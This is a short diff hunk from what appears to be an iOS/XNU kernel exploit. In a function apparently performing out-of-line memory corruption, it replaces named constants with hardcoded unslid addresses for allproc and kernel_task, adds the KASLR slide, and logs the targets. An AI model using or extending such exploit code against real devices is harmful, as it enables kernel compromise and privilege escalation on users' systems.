@@ -36116,8 +36116,8 @@ void r567_ool_corrupt(void) {
             return;
         }
     }
-    uint64_t target_allproc = ALLPROC_UNSLID + g_kaslr_slide;
-    uint64_t target_ktask = KERNEL_TASK_UNSLID + g_kaslr_slide;
+    uint64_t target_allproc = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
+    uint64_t target_ktask = 0xFFFFFFF00AC54000ULL + g_kaslr_slide;
     rlog("KASLR slide: 0x%llx\n", (unsigned long long)g_kaslr_slide);
     rlog("Target allproc: 0x%llx\n", (unsigned long long)target_allproc);
     rlog("Target kernel_task: 0x%llx\n\n", (unsigned long long)target_ktask);
